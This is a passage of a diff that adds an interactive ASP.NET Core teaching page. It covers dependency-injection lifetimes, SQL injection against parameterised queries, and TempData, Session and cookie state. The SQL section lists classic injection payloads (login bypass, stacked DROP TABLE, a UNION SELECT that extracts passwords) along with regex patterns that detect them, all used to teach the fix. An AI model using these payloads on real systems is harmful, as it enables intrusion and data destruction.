+    body.querySelector("#aio").addEventListener("input", function () { IO = Number(this.value); body.querySelector("#aiov").textContent = IO; clearT(); build(); });
+    body.querySelector("#arun").addEventListener("click", run);
+    press(amodeEl, "data-am", mode);
+    build();
+  }
+},
+
+/* ---------------- 3 · DI lifetimes ---------------- */
+{
+  id: "di", nav: "DI lifetimes", u: "U4",
+  tag: "U4 · ncc-35 / ncc-47 / ncc-66", title: "DI lifetimes and the captive dependency",
+  hook: "A Singleton is constructed once. If it asks for a Scoped service, it keeps <b>that one request's instance forever</b> — every later request silently uses request 1's object. That is a captive dependency.",
+  logic:
+    "<p><b>The container is a registry:</b> <code>service → (implementation, lifetime)</code>. When an instance is needed it resolves the constructor's parameters recursively from the current scope, and caches the result according to the lifetime. Constructor injection is how the dependency arrives: <code>public OrderController(IOrderService svc)</code> — the controller never calls <code>new</code> on its services.</p>" +
+    "<p><b>Singleton</b> — created on first resolve, one instance for the whole app (the root scope), disposed at application shutdown. <b>Scoped</b> — one instance per HTTP request, cached in that request's scope, disposed at the end of the request. <b>Transient</b> — a new instance every time it is resolved; the container still tracks and disposes it when its scope ends.</p>" +
+    "<p><b>The rule:</b> a consumer may depend on something with the same or a longer lifetime. A Singleton must never depend on Scoped. When it does, the scoped instance is captured — it outlives its own scope. Disposal makes it worse: the request scope disposes the captured object (a <code>DbContext</code>) after request 1, while the Singleton still holds it; request 2 fails with <code>ObjectDisposedException</code> or, if concurrent, 'a second operation was started on this context'.</p>" +
+    "<p><code>DbContext</code> is registered <b>Scoped</b> — so never inject it into a Singleton. In Development, scope validation throws 'Cannot resolve scoped service from the root provider' to catch the direct version of the bug.</p>",
+  myth: { m: "A Singleton that injects a Scoped service gets the right per-request instance each time.", t: "It gets the instance from the request that constructed it, holds it forever, and reuses it for every later request — now effectively a Singleton." },
+  marks: [
+    ["Singleton · 2", "One instance per application lifetime; created on first resolve, shared everywhere, disposed at shutdown. Use for stateless config, caches, a clock."],
+    ["Scoped · 2", "One instance per HTTP request, shared by everything resolved in that request; disposed at request end. <code>DbContext</code> is Scoped."],
+    ["Transient · 1", "New instance on every resolve; light, stateless helpers. Captured by a Singleton, it becomes effectively a Singleton."],
+    ["Container flow · 2", "Register in <code>Program.cs</code> → controller declares the dependency in its constructor → container resolves it recursively → scope disposes at request end."],
+    ["Captive trap · 2", "Never inject a Scoped service into a Singleton: the captured object lives past its scope and is disposed under it."],
+    ["Registration line · 1", "<code>builder.Services.AddScoped&lt;IOrderService, OrderService&gt;();</code>"]
+  ],
+  refs: ["ncc-35", "ncc-47", "ncc-66"],
+  build: function (body) {
+    var life = { rep: "scoped", ord: "scoped" };
+    var LNAME = { single: "Singleton", scoped: "Scoped", trans: "Transient" };
+    var shown = 3, replayTimer = null;
+
+    body.innerHTML =
+      '<div class="vcard">' +
+        '<div class="vctl"><span class="alabel" style="min-width:96px">ReportService</span><div class="seg" id="direp">' +
+          ["single", "scoped", "trans"].map(function (l) { return '<button data-life="rep:' + l + '" aria-pressed="false">' + LNAME[l] + '</button>'; }).join("") +
+        '</div></div>' +
+        '<div class="vctl"><span class="alabel" style="min-width:96px">OrderService</span><div class="seg" id="diord">' +
+          ["single", "scoped", "trans"].map(function (l) { return '<button data-life="ord:' + l + '" aria-pressed="false">' + LNAME[l] + '</button>'; }).join("") +
+        '</div></div>' +
+        '<div class="vctl" style="margin-bottom:2px"><button class="go" id="direplay">Replay 3 requests ▶</button><span class="vstep">Controller and AppDbContext are always Scoped</span></div>' +
+        '<div class="scrollx" style="margin-top:8px"><table class="vtbl" id="ditbl"></table></div>' +
+        '<div id="diwarn"></div>' +
+        '<p class="vnote"><b>Read the columns:</b> the Root column holds Singletons (born once, live forever). Each Request column is one scope. Chips: <span class="inst s">S1</span> singleton · <span class="inst c">C1</span> scoped for request 1 · <span class="inst t">T1</span> transient. Try <b>ReportService = Singleton, OrderService = Scoped</b>, then watch request 2.</p>' +
+      '</div>' +
+      '<div class="vcard"><h3 class="vh3">The registration and the injection</h3>' +
+        '<pre class="code">' + esc([
+          "builder.Services.AddSingleton<IClock, SystemClock>();",
+          "builder.Services.AddScoped<IOrderService, OrderService>();",
+          "builder.Services.AddTransient<IEmailSender, SmtpEmailSender>();",
+          "",
+          "public class OrderController : Controller",
+          "{",
+          "    private readonly IOrderService _orders;",
+          "    public OrderController(IOrderService orders)   // container injects it",
+          "    {",
+          "        _orders = orders;",
+          "    }",
+          "}"
+        ].join("\n")) + '</pre>' +
+        '<ul class="ulist">' +
+          '<li><b>What the container does per request:</b> creates a scope → resolves the controller → resolves constructor parameters recursively (caching Scoped / Singleton, new Transient) → runs the action → <b>disposes the scope</b> (disposes scoped and tracked transient objects in reverse order).</li>' +
+          '<li><b>Root scope</b> holds Singletons; they are disposed only when the app stops.</li>' +
+          '<li><b>Two service categories:</b> framework services the host registers (routing, logging, <code>DbContext</code> if you add it) and application services you register in <code>Program.cs</code>.</li>' +
+        '</ul>' +
+      '</div>';
+
+    var tbl = body.querySelector("#ditbl"), warnEl = body.querySelector("#diwarn"), ctl = body.querySelector("#direplay");
+
+    function sim(repL, ordL) {
+      var defs = {
+        Controller: { life: "scoped", deps: ["Report"] },
+        Report: { life: repL, deps: ["Order"] },
+        Order: { life: ordL, deps: ["DbContext"] },
+        DbContext: { life: "scoped", deps: [] }
+      };
+      var sN = 0, tN = 0, reqN = 0;
+      var root = {}, singles = [], seen = {};
+      var rows = { Controller: [null, null, null, null], Report: [null, null, null, null], Order: [null, null, null, null], DbContext: [null, null, null, null] };
+
+      function markSeen(node) { seen[node.name] = node; node.deps.forEach(markSeen); }
+      function resolve(name, scope) {
+        var l = defs[name].life, node;
+        if (l === "single") {
+          if (root[name]) { markSeen(root[name]); return root[name]; }
+          node = { name: name, life: l, id: "S" + (++sN), deps: [], bornAt: reqN };
+          root[name] = node; singles.push(node);
+          node.deps = defs[name].deps.map(function (d) { return resolve(d, scope); });
+          markSeen(node);
+          return node;
+        }
+        if (l === "scoped") {
+          if (scope[name]) { markSeen(scope[name]); return scope[name]; }
+          node = { name: name, life: l, id: "C" + reqN, deps: [], bornAt: reqN };
+          scope[name] = node;
+          node.deps = defs[name].deps.map(function (d) { return resolve(d, scope); });
+          markSeen(node);
+          return node;
+        }
+        node = { name: name, life: l, id: "T" + (++tN), deps: [], bornAt: reqN };
+        node.deps = defs[name].deps.map(function (d) { return resolve(d, scope); });
+        markSeen(node);
+        return node;
+      }
+      for (reqN = 1; reqN <= 3; reqN++) {
+        seen = {};
+        resolve("Controller", {});
+        Object.keys(rows).forEach(function (k) { rows[k][reqN] = seen[k] || null; });
+      }
+      // captured dependencies (direct non-singleton dependency subtree of each singleton)
+      var captures = [], byName = [];
+      function walk(node, out) { node.deps.forEach(function (d) { out.push(d); walk(d, out); }); }
+      singles.forEach(function (s) {
+        s.deps.forEach(function (d) {
+          if (d.life === "single") return;
+          var sub = [d]; walk(d, sub);
+          var scoped = sub.filter(function (x) { return x.life === "scoped"; });
+          var trans = sub.filter(function (x) { return x.life === "trans"; });
+          if (scoped.length) {
+            scoped.forEach(function (sc) {
+              var rec = { by: s, node: sc, via: d === sc ? null : d, scoped: true };
+              captures.push(rec);
+              var e = byName.filter(function (x) { return x.node === sc; })[0];
+              if (!e) byName.push(rec);
+            });
+          } else if (trans.length) {
+            trans.forEach(function (tr) {
+              var rec = { by: s, node: tr, via: d === tr ? null : d, scoped: false };
+              captures.push(rec);
+              var e2 = byName.filter(function (x) { return x.node === tr; })[0];
+              if (!e2) byName.push(rec);
+            });
+          }
+        });
+      });
+      return { rows: rows, singles: singles, captures: captures, byName: byName };
+    }
+
+    function chip(node) {
+      var cls = node.life === "single" ? "s" : node.life === "scoped" ? "c" : "t";
+      return '<span class="inst ' + cls + '">' + esc(node.id) + '</span>';
+    }
+
+    function draw() {
+      var r = sim(life.rep, life.ord);
+      var head = '<tr><th>Service</th><th>Root · app lifetime</th><th' + (shown < 1 ? ' class="pcol"' : '') + '>Request 1</th><th' + (shown < 2 ? ' class="pcol"' : '') + '>Request 2</th><th' + (shown < 3 ? ' class="pcol"' : '') + '>Request 3</th></tr>';
+      var ROWS = [
+        ["Controller", "Controller", "always Scoped"],
+        ["Report", "ReportService", "you chose " + LNAME[life.rep]],
+        ["Order", "OrderService", "you chose " + LNAME[life.ord]],
+        ["DbContext", "AppDbContext", "always Scoped"]
+      ];
+      var html = head;
+      ROWS.forEach(function (row) {
+        var key = row[0];
+        // root column
+        var rootCells = r.singles.filter(function (s) { return s.name === key; });
+        var rootHtml = rootCells.length
+          ? rootCells.map(function (s) { return chip(s) + '<span class="dinote info">app-wide · born in request ' + s.bornAt + '</span>'; }).join("")
+          : '<span style="color:var(--dim)">—</span>';
+        html += '<tr><td>' + esc(row[1]) + '<small>' + esc(row[2]) + '</small></td><td>' + rootHtml + '</td>';
+        for (var q = 1; q <= 3; q++) {
+          var node = r.rows[key][q];
+          var cell = "";
+          if (!node) cell = "—";
+          else {
+            var note = "", ncls = " dinote";
+            if (node.life === "single") {
+              note = q === node.bornAt ? "created here (first resolve)" : "same instance — shared by every request";
+              ncls += " info";
+            } else if (node.life === "scoped") {
+              var cap = r.byName.filter(function (x) { return x.node === node; })[0];
+              if (cap) {
+                note = q === node.bornAt ? "captured by " + cap.by.id + " ⚠" : "still " + cap.by.id + "'s instance ⚠ — not a fresh one";
+                ncls = " dinote";
+              } else { note = "new per request"; ncls += " dim"; }
+            } else {
+              var capT = r.byName.filter(function (x) { return x.node === node; })[0];
+              if (capT) { note = "captured by " + capT.by.id + " ⚠ — reused forever"; ncls = " dinote"; }
+              else { note = "new on each resolve"; ncls += " dim"; }
+            }
+            cell = chip(node) + '<span class="' + ncls + '">' + esc(note) + '</span>';
+          }
+          html += '<td' + (shown < q ? ' class="pcol"' : '') + '>' + cell + '</td>';
+        }
+        html += '</tr>';
+      });
+      tbl.innerHTML = html;
+
+      // warnings
+      var msgs = [];
+      var seenBad = {};
+      r.captures.forEach(function (cap) {
+        if (cap.scoped) {
+          if (seenBad[cap.by.name]) return;
+          seenBad[cap.by.name] = 1;
+          var path = cap.via ? " through " + esc(cap.via.name) + " (" + esc(cap.via.id) + ", " + LNAME[cap.via.life] + ")" : "";
+          msgs.push('<div class="vmsg bad"><b>Captive dependency:</b> ' + esc(cap.by.name) + ' (' + esc(cap.by.id) + ', Singleton) captures ' + esc(cap.node.name) + ' (' + esc(cap.node.id) + ', Scoped)' + path + '. ' + esc(cap.node.name) + ' was created in request ' + cap.node.bornAt + ' and now lives for the whole app. When request ' + cap.node.bornAt + ' ends, its scope disposes ' + esc(cap.node.id) + ' — while ' + esc(cap.by.id) + ' still holds it. Request 2 hits a disposed object (<code>ObjectDisposedException</code>), or two requests race on one <code>DbContext</code>.' + (cap.via && cap.via.life === "trans" ? ' Also, ' + esc(cap.via.name) + ' (' + esc(cap.via.id) + ') is Transient but held by the Singleton, so it is effectively a Singleton too.' : '') + '</div>');
+        } else {
+          msgs.push('<div class="vmsg warn"><b>Captured transient:</b> ' + esc(cap.by.name) + ' (' + esc(cap.by.id) + ', Singleton) holds ' + esc(cap.node.name) + ' (' + esc(cap.node.id) + ', Transient). A transient is supposed to be new on every resolve; captured by a singleton it is created once and reused forever — effectively a singleton. Harmless only if it is truly stateless and cheap; usually a design smell.</div>');
+        }
+      });
+      if (!r.captures.length) {
+        msgs.push('<div class="vmsg ok"><b>Clean lifetimes.</b> No singleton captures a shorter-lived service. ' +
+          (life.rep === "single" ? "ReportService is a singleton and OrderService is a singleton — fine (same lifetime). " : "") +
+          (life.rep === "single" && life.ord === "trans" ? "" : "") +
+          'Every request gets its own ' + (life.rep === "scoped" ? "ReportService, " : "") + (life.ord === "scoped" ? "OrderService and " : (life.ord === "trans" ? "" : "")) + 'AppDbContext.</div>');
+      }
+      warnEl.innerHTML = msgs.join("");
+    }
+
+    body.addEventListener("click", function (e) {
+      var b = e.target.closest("[data-life]"); if (!b) return;
+      var p = b.dataset.life.split(":");
+      life[p[0]] = p[1];
+      draw();
+    });
+    ctl.addEventListener("click", function () {
+      clearT(); shown = 1; draw();
+      later(function () { shown = 2; draw(); }, 520);
+      later(function () { shown = 3; draw(); }, 1040);
+    });
+    function sync() {
+      press(body.querySelector("#direp"), "data-life", null);
+      Array.prototype.forEach.call(body.querySelectorAll("#direp [data-life]"), function (b) { b.setAttribute("aria-pressed", String(b.dataset.life === "rep:" + life.rep)); });
+      Array.prototype.forEach.call(body.querySelectorAll("#diord [data-life]"), function (b) { b.setAttribute("aria-pressed", String(b.dataset.life === "ord:" + life.ord)); });
+    }
+    // re-press after every draw via wrapper
+    var origDraw = draw;
+    draw = function () { origDraw(); sync(); };
+    draw();
+  }
+},
+
+/* ---------------- 4 · SQLi two lanes ---------------- */
+{
+  id: "sqli", nav: "SQLi: two lanes", u: "U8",
+  tag: "U8 · ncc-45 / ncc-70 / ncc-78", title: "SQL injection: two lanes, not one string",
+  hook: "A query is parsed once. Concatenation lets the user's text change <b>what gets parsed</b>. Parameters fix the SQL text first and bind the value afterwards — the database never parses the value, so nothing in it can become syntax.",
+  logic:
+    "<p><b>The engine does two jobs in order:</b> (1) <b>parse &amp; plan</b> a SQL text, then (2) <b>execute</b> it with parameter values bound as typed data.</p>" +
+    "<p><b>Concatenation puts the value inside the text during job 1.</b> Characters the attacker chose become syntax: a quote closes the string, <code>--</code> comments out the rest of the line, <code>OR 1=1</code> makes the WHERE always true. Every value is a different SQL string — a new parse and plan — and any key can reach the parser.</p>" +
+    "<p><b>Parameters put a placeholder in the text (<code>@name</code>).</b> The parser builds one fixed tree and caches one plan. The value arrives on a separate channel and is bound to the placeholder as a literal value. The classic payload becomes an odd-looking name that matches nobody.</p>" +
+    "<p><b>The fixes:</b> parameterised <code>SqlCommand</code> (<code>Parameters.AddWithValue</code>) or EF LINQ / <code>FromSqlInterpolated</code>; never build SQL with <code>+</code> or <code>$&quot;…&quot;</code> around input; a least-privilege database user; input validation as defence in depth. Stored procedures are only safe if they don't build dynamic SQL from their parameters.</p>",
+  myth: { m: "You stop SQL injection by escaping quotes in the input.", t: "Escaping by hand misses numeric contexts, second-order data and encoding tricks. Parameters keep the value on a separate data channel, so the parser never sees it." },
+  marks: [
+    ["Cause · 1", "User input is concatenated into the SQL text, so it changes the query's syntax."],
+    ["Login bypass · 2", "<code>' OR '1'='1' --</code> turns <code>WHERE Name='…' AND Password='…'</code> into an always-true WHERE and comments out the password check → logs in as the first user."],
+    ["Other variants · 1", "<code>admin' --</code>, <code>'; DROP TABLE Users; --</code>, <code>' UNION SELECT … --</code>."],
+    ["Fix · 1", "Parameterised query (<code>@name</code> + <code>Parameters.AddWithValue</code>) or an ORM; least-privilege DB user; validation as defence in depth."]
+  ],
+  refs: ["ncc-45", "ncc-70", "ncc-78", "ncc-37"],
+  build: function (body) {
+    var PAYLOADS = [
+      { label: "login bypass", v: "' OR '1'='1' --" },
+      { label: "admin comment", v: "admin' --" },
+      { label: "stacked DROP", v: "x'; DROP TABLE Users; --" },
+      { label: "UNION probe", v: "' UNION SELECT Username, Password FROM Users --" },
+      { label: "normal name", v: "ram" }
+    ];
+    var QUIZ = [
+      { code: 'var cmd = new SqlCommand("SELECT * FROM Users WHERE Name=@n", con);\ncmd.Parameters.AddWithValue("@n", name);', safe: true, why: "Parameterised: the SQL text is fixed and the value travels separately. It can never become syntax." },
+      { code: 'var cmd = new SqlCommand("SELECT * FROM Users WHERE Name=\'" + name + "\'", con);', safe: false, why: "Concatenation: the value is melted into the SQL text before parsing — the classic injection." },
+      { code: 'var u = await db.Users.Where(x => x.Name == name).FirstOrDefaultAsync();', safe: true, why: "EF Core LINQ builds a parameterised query; the captured variable name becomes a SQL parameter." },
+      { code: 'var u = db.Users.FromSqlRaw($"SELECT * FROM Users WHERE Name=\'{name}\'").FirstOrDefault();', safe: false, why: "Raw SQL with C# interpolation: the string is built before EF sees it — plain concatenation. FromSql ($\"…{name}\") or FromSqlInterpolated ($\"…{name}\") is parameterised." },
+      { code: 'var safeName = name.Replace("\'", "\'\'");\nvar cmd = new SqlCommand("SELECT * FROM Users WHERE Name=\'" + safeName + "\'", con);', safe: false, why: "Hand-escaping quotes is fragile (numeric contexts, encodings, second-order data) and is not the accepted fix — parameters are." }
+    ];
+
+    var mode = "concat", pv = PAYLOADS[0].v, step = 0;
+
+    body.innerHTML =
+      '<div class="vcard">' +
+        '<div class="vctl">' +
+          '<div class="seg" id="smode">' +
+            '<button data-sm="concat" aria-pressed="true">Concatenated</button>' +
+            '<button data-sm="param" aria-pressed="false">Parameterised</button>' +
+          '</div>' +
+        '</div>' +
+        '<div class="vctl" style="align-items:stretch">' +
+          '<div class="field" style="flex:1 1 240px"><label>Name typed by the attacker</label><input id="sinput" type="text" spellcheck="false" value="\' OR \'1\'=\'1\' --" /></div>' +
+        '</div>' +
+        '<div class="vctl" id="spayloads" style="margin-bottom:10px">' +
+          PAYLOADS.map(function (p, i) { return '<button class="ghost" data-pi="' + i + '" style="font-family:ui-monospace,monospace;font-size:11.5px">' + esc(p.label) + '</button>'; }).join("") +
+        '</div>' +
+        '<div class="vctl" id="sctl"></div>' +
+        '<div class="dsteps" id="ssteps"></div>' +
+        '<div class="vmsg" id="smsg" style="margin-top:11px"></div>' +
+      '</div>' +
+      '<div class="vcard"><div class="vctl"><h3 class="vh3" style="margin:0">Safe or not? — answer first, then read why</h3><span class="qscore" id="squizscore"></span></div><div id="squiz"></div></div>';
+
+    var input = body.querySelector("#sinput"), smodeEl = body.querySelector("#smode"), stepsEl = body.querySelector("#ssteps"), msgEl = body.querySelector("#smsg");
+
+    function classify(v) {
+      if (/;\s*drop\b/i.test(v)) return "drop";
+      if (/\bunion\s+select\b/i.test(v)) return "union";
+      if (/'\s*or\s+/i.test(v) || /\bor\s+'?\d+'?\s*=\s*'?\d+'?/i.test(v)) return "or";
+      if (/--/.test(v)) return "comment";
+      return "normal";
+    }
+    function verdict(m, kind, v) {
+      if (m !== "concat") return { ok: true, line: "0 rows — the payload is just text", body: "<b>0 rows.</b> The database compared <code>Name</code> with the literal string <code>" + esc(v) + "</code> as a typed value — quotes, dashes and keywords are ordinary characters inside it. No user has that name → login fails. <b>The injection is dead.</b>" };
+      if (kind === "or") return { ok: false, line: "all users returned → logged in as the first (usually admin)", body: "<b>Login bypassed.</b> <code>OR '1'='1'</code> makes the WHERE true for every row and <code>--</code> comments out the password check, so the query returns the first user — the app signs the attacker in as that user." };
+      if (kind === "comment") return { ok: false, line: "admin row returned — password check commented out", body: "<b>Logged in as admin.</b> The name matches <code>admin</code> and everything after <code>--</code> — including <code>AND Password = …</code> — is a comment. The attacker only needs a valid username." };
+      if (kind === "drop") return { ok: false, line: "second statement runs — DROP TABLE Users", body: "<b>Destructive.</b> The injected <code>;</code> starts a second statement. SQL Server's <code>SqlCommand</code> allows stacked statements in one batch, so <code>DROP TABLE Users</code> executes. Providers that allow only one statement per call would reject this payload." };
+      if (kind === "union") return { ok: false, line: "attacker rows merged into the result set", body: "<b>Data theft.</b> <code>UNION SELECT</code> appends attacker-chosen rows to the result — it needs the same number and compatible types of columns, which the attacker probes for." };
+      return { ok: true, line: "1 row — a normal name", body: "<b>1 row.</b> A normal value with no injected syntax behaves as expected. With concatenation that is luck, not safety — try another payload." };
+    }
+    function buildSteps(m, v) {
+      var concat = m === "concat", kind = classify(v);
+      var steps = [];
+      // 1 compose
+      var compose;
+      if (concat) {
+        compose = '<pre class="code">' + esc("SELECT * FROM Users WHERE Name='") + '<mark class="inj">' + esc(v) + '</mark>' + esc("' AND Password='<pw>'") + '</pre>';
+      } else {
+        compose = '<pre class="code">' + esc("SELECT * FROM Users WHERE Name=@name AND Password=@pw") + "\n" + esc("-- the text is fixed; the value is not in it") + '</pre>';
+      }
+      steps.push({
+        t: "1 · Compose the text",
+        d: concat ? "The C# code glues the input straight into the SQL string — before the database ever sees it." : "The C# code passes the SQL text with placeholders and hands the value over separately.",
+        h: compose
+      });
+      // 2 parse
+      var tree;
+      if (concat) {
+        if (kind === "or") tree = esc("WHERE\n  OR\n  ├─ Name = ''\n  └─ 1 = 1        ") + '<span class="bad">← injected: always TRUE</span>\n' + esc("  -- AND Password = '<pw>'   ") + '<span class="bad">← commented out</span>';
+        else if (kind === "comment") tree = esc("WHERE\n  Name = 'admin'   ") + '<span class="bad">← matches the admin row</span>\n' + esc("  -- AND Password = '<pw>'   ") + '<span class="bad">← commented out: no password check</span>';
+        else if (kind === "drop") tree = esc("Statement 1: SELECT * FROM Users WHERE Name = 'x'\nStatement 2: ") + '<span class="bad">DROP TABLE Users   ← injected statement</span>';
+        else if (kind === "union") tree = esc("SELECT * FROM Users WHERE Name = ''\n") + '<span class="bad">UNION SELECT Username, Password FROM Users   ← injected rows (needs matching column count)</span>';
+        else tree = esc("WHERE\n  Name = 'ram'   ") + '<span class="good">← one plain string literal; no injected syntax</span>';
+      } else {
+        tree = esc("WHERE\n  Name = @name      ") + '<span class="good">← placeholder node — the parser never sees the value</span>\n' + esc("  AND Password = @pw");
+      }
+      steps.push({
+        t: "2 · Parse into syntax",
+        d: concat ? "The parser reads the finished string as SQL. It cannot tell the user's text from the query's own code." : "The parser reads only the fixed text. The placeholder is a node in the tree — one fixed shape whatever the user types.",
+        h: '<div class="treebox">' + tree + '</div>'
+      });
+      // 3 plan
+      steps.push({
+        t: "3 · Plan",
+        d: concat ? "Every distinct input is a different SQL string → a fresh parse and usually a fresh plan. An attack payload is just another plan to the database." : "The plan for @name is built once and cached; the next user with the same query shape reuses it. The value never affects the plan.",
+        h: '<div class="treebox">' + (concat ? esc("plan built from the CURRENT string") + '<span class="bad">   ← cache misses; shape changes with the input</span>' : esc("cache hit: plan(WHERE Name = @name AND Password = @pw)") + '<span class="good">   ← reused for every user</span>') + '</div>'
+      });
+      // 4 bind
+      steps.push({
+        t: "4 · Bind values (or find nothing to bind)",
+        d: concat ? "Nothing to bind: the value was already melted into the SQL text before parsing. That is the whole bug." : "The provider sends the value separately and binds it to @name as a typed nvarchar. The parser has already finished — this is data, not SQL.",
+        h: concat ? '<div class="treebox">' + esc("(no bind step — the value is inside the parsed text)") + '</div>' : '<div class="treebox">' + esc("@name := " + JSON.stringify(v) + "   as nvarchar") + '\n' + esc('@pw   := "<the password from the form>"') + '<span class="good">   ← bound as a literal value</span></div>'
+      });
+      // 5 execute
+      var vd = verdict(m, kind, v);
+      steps.push({
+        t: "5 · Execute",
+        d: concat ? (vd.ok ? "This input happened to be harmless — but the mechanism was open." : "The rewritten WHERE / extra statement runs with the application's database privileges.") : "The comparison is <code>Name = N'…payload…'</code> — one literal value against one column.",
+        h: '<div class="treebox">' + (vd.ok ? '<span class="good">' : '<span class="bad">') + esc(vd.line) + '</span></div>'
+      });
+      return { steps: steps, vd: vd };
+    }
+    function draw() {
+      press(smodeEl, "data-sm", mode);
+      var res = buildSteps(mode, pv);
+      stepsEl.innerHTML = res.steps.map(function (s, i) {
+        var cls = i < step ? "past" : i === step ? "now" : "future";
+        return '<div class="dstep ' + cls + '"><h4><i>' + esc(s.t.split(" · ")[0]) + '</i>' + esc(s.t.split(" · ")[1] || "") + '</h4><p>' + s.d + '</p>' + (s.h || "") + '</div>';
+      }).join("");
+      msgEl.className = "vmsg " + (res.vd.ok ? "ok" : "bad");
+      msgEl.innerHTML = res.vd.body;
+      Array.prototype.forEach.call(body.querySelectorAll("#spayloads [data-pi]"), function (b) {
+        b.setAttribute("aria-pressed", String(PAYLOADS[Number(b.dataset.pi)].v === pv));
+      });
+      if (st) st.refresh();
+    }
+    var st = stepper(body.querySelector("#sctl"), {
+      getCount: function () { return 5; },
+      getIndex: function () { return step; },
+      setIndex: function (i) { step = i; },
+      draw: draw,
+      label: function (i) { return "Stage " + (i + 1) + " of 5"; },
+      autoMs: 1300
+    });
+    smodeEl.addEventListener("click", function (e) {
+      var b = e.target.closest("[data-sm]"); if (!b) return;
+      mode = b.dataset.sm; step = 0; draw();
+    });
+    body.querySelector("#spayloads").addEventListener("click", function (e) {
+      var b = e.target.closest("[data-pi]"); if (!b) return;
+      pv = PAYLOADS[Number(b.dataset.pi)].v; input.value = pv; step = 0; draw();
+    });
+    input.addEventListener("input", function () { pv = input.value; draw(); });
+
+    // quiz
+    var quizEl = body.querySelector("#squiz"), scoreEl = body.querySelector("#squizscore");
+    var answered = {};
+    function quizDraw() {
+      quizEl.innerHTML = QUIZ.map(function (q, i) {
+        var a = answered[i];
+        return '<div class="qitem' + (a !== undefined ? " answered " + (a === q.safe ? "right" : "wrong") : "") + '">' +
+          '<pre class="qcode">' + esc(q.code) + '</pre>' +
+          '<div class="qbtns"><button class="ghost" data-qi="' + i + '" data-qs="1" aria-pressed="' + (a === true) + '">Safe</button>' +
+          '<button class="ghost" data-qi="' + i + '" data-qs="0" aria-pressed="' + (a === false) + '">Unsafe</button></div>' +
+          (a !== undefined ? '<p class="qans"><b>' + (a === q.safe ? "Correct." : "Not quite — it is " + (q.safe ? "safe." : "unsafe.")) + '</b> ' + esc(q.why) + '</p>' : "") +
+        '</div>';
+      }).join("");
+      var done = Object.keys(answered).length;
+      var right = QUIZ.filter(function (q, i) { return answered[i] === q.safe; }).length;
+      scoreEl.textContent = done ? right + " / " + done + " correct" : QUIZ.length + " snippets";
+    }
+    quizEl.addEventListener("click", function (e) {
+      var b = e.target.closest("[data-qs]"); if (!b) return;
+      answered[Number(b.dataset.qi)] = b.dataset.qs === "1";
+      quizDraw();
+    });
+    quizDraw();
+    draw();
+  }
+},
+
+/* ---------------- 5 · state trace ---------------- */
+{
+  id: "state", nav: "State trace", u: "U6",
+  tag: "U6 · ncc-21 / ncc-32 / ncc-10", title: "A cookie called session — and a TempData that's a cookie",
+  hook: "ASP.NET Core's default TempData provider stores your flash message <b>in a cookie</b>. It rides in the 302 response, reaches the browser, comes back with the next GET — and is deleted the moment the page reads it.",
+  logic:
+    "<p><b>HTTP is stateless, so anything remembered lives either on the client</b> (cookie, localStorage, query string, hidden field) <b>or on the server</b> keyed by something the client sends (session-id cookie, TempData key).</p>" +
+    "<p><b>ViewData / ViewBag</b> live in server memory for the current request only: a controller-to-view dictionary (<code>ViewData[\"Title\"]</code>) or a dynamic wrapper (<code>ViewBag.Title</code>). They die when the response is sent and cannot survive a redirect.</p>" +
+    "<p><b>TempData</b> survives exactly one redirect. With the default <code>CookieTempDataProvider</code> the value is serialised into a cookie on the 302 response; the next request reads it once and the provider deletes the cookie. That is the Post-Redirect-Get pattern: POST saves, sets a message, redirects; GET shows the message once. <code>TempData.Peek(\"msg\")</code> reads without deleting.</p>" +
+    "<p><b>Session is the opposite:</b> the data stays on the server in a session store (in-memory by default — Redis or SQL for a web farm) and the cookie carries only the random session id. It lives for the whole session — until idle timeout (default 20 min) or <code>Abandon()</code>. Enable with <code>AddSession()</code>, <code>UseSession()</code>, then <code>HttpContext.Session.SetString(\"user\", \"ram\")</code>. On multiple servers you need sticky sessions or a distributed cache.</p>" +
+    "<p><b>Client-side stores:</b> cookies ~4 KB and sent on every request to the domain (set <code>HttpOnly</code>, <code>Secure</code>, <code>SameSite</code>); localStorage 5–10 MB, JS only, never sent automatically; query string visible and bookmarkable; hidden field part of the form. Never put secrets or permissions client-side.</p>",
+  myth: { m: "TempData lives on the server until the next request; ViewData survives a redirect.", t: "Default TempData travels in a cookie and is read-once; ViewData is request-scoped and dies with the response. Session data is the one stored on the server." },
+  marks: [
+    ["TempData · 2", "Survives one redirect, removed after read; default storage is a cookie (or session if configured); type <code>object</code>; use for PRG messages."],
+    ["ViewData / ViewBag · 1", "One request, controller → view; ViewData is a dictionary, ViewBag a dynamic wrapper over it."],
+    ["Session · 1.5", "Whole session per user; data on the server, session-id cookie; needs <code>AddSession</code> + <code>UseSession</code>; expires after idle timeout."],
+    ["PRG example · 0.5", "<code>TempData[\"msg\"] = \"Order saved\"; return RedirectToAction(\"Index\");</code> then <code>@TempData[\"msg\"]</code> in the view."],
+    ["Client side · 0", "Cookie (~4 KB, every request, flags), query string (visible), hidden field (form), localStorage (JS only, 5–10 MB)."]
+  ],
+  refs: ["ncc-21", "ncc-32", "ncc-10", "ncc-77", "ncc-22"],
+  build: function (body) {
+    var STEPS = [
+      {
+        title: "POST /Orders/Create — the action saves the order and redirects",
+        reqH: '<div class="tmini"><b>POST</b> /Orders/Create</div><div class="tmini dim">Item=Laptop&amp;Qty=1</div>' +
+          '<div class="ck">Cookie: .AspNetCore.Session=abc123<small>sent on every request to this site</small></div>',
+        srvH: '<div class="tmini">db.Save(order);</div><div class="tmini">TempData["msg"] = "Order saved";</div><div class="tmini">return RedirectToAction("Index");</div>' +
+          '<div class="ck">Session store · abc123 → user=ram<small>server memory (unchanged)</small></div>',
+        resH: '<div class="tmini"><b>302 Found</b></div><div class="tmini dim">Location: /Orders/Index</div>' +
+          '<div class="ck set">Set-Cookie: TempData=msg%3DOrder+saved<small>TempData rides in a cookie ← the surprising bit</small></div>' +
+          '<div class="tmini dim">ViewData was never rendered: the action redirected, so it died with this request.</div>',
+        tracks: [
+          ["dead", "died with the POST", "ViewData (one request)", "Nothing was rendered — the action redirected. ViewData only exists inside the request that sets it."],
+          ["set", "set — in the 302 cookie", "TempData (one redirect)", "Queued for the next request and serialised into the redirect's cookie."],
+          ["live", "live", "Session (whole session)", "The session-id cookie abc123 still maps to user=ram on the server."]
+        ]
+      },
+      {
+        title: "The browser follows the 302 → GET /Orders/Index with both cookies",
+        reqH: '<div class="tmini"><b>GET</b> /Orders/Index</div>' +
+          '<div class="ck">Cookie: .AspNetCore.Session=abc123</div>' +
+          '<div class="ck set">Cookie: TempData=msg=Order+saved<small>stored by the browser from the 302</small></div>',
